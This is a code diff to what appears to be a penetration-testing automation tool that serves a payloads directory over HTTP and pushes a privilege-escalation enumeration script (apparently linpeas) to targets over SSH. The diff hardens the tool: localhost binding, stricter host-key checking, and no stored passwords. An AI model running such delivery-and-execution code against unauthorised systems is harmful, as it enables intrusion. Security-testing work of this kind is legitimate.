@@ -54,17 +54,19 @@ KERNEL_HINTS = [
 ]
 
 
-def serve(payload_dir: str = "payloads", port: int = 8888) -> subprocess.Popen:
+def serve(payload_dir: str = "payloads", port: int = 8888, bind_host: str = "127.0.0.1") -> subprocess.Popen:
+    if bind_host in {"0.0.0.0", "::"}:
+        raise ValueError("payload server must not bind to all network interfaces")
     d = Path(payload_dir)
     d.mkdir(parents=True, exist_ok=True)
     proc = subprocess.Popen(
-        ["python3", "-m", "http.server", str(port), "--bind", "0.0.0.0"],
+        ["python3", "-m", "http.server", str(port), "--bind", bind_host],
         cwd=str(d),
         stdout=subprocess.DEVNULL,
         stderr=subprocess.DEVNULL,
     )
     time.sleep(0.5)
-    log.info("payload server: http://0.0.0.0:%d (serving %s)", port, d.resolve())
+    log.info("payload server: http://%s:%d (serving %s)", bind_host, port, d.resolve())
     return proc
 
 
@@ -79,7 +81,7 @@ def deliver_and_run(ip: str, user: str, password: str | None = None, key: str | 
         f"rm -f lp.sh"
     )
 
-    base_ssh = f"ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 -p {ssh_port} {user}@{ip}"
+    base_ssh = f"ssh -o StrictHostKeyChecking=accept-new -o ConnectTimeout=15 -p {ssh_port} {user}@{ip}"
     env = None
     if key:
         cmd = f"{base_ssh} -i {Path(key).expanduser()} -o IdentitiesOnly=yes {shlex_quote(remote)}"
@@ -92,7 +94,7 @@ def deliver_and_run(ip: str, user: str, password: str | None = None, key: str | 
         return ""
 
     text = run(cmd, "linpeas", timeout=1800, ip=ip, port=ssh_port, kind="privesc", env=env)
-    state.add_cred(ip, ssh_port, "ssh", user, password or "", str(Path(key).expanduser()) if key else "", "user-supplied")
+    state.add_cred(ip, ssh_port, "ssh", user, source="user-supplied")
     return text
 
 
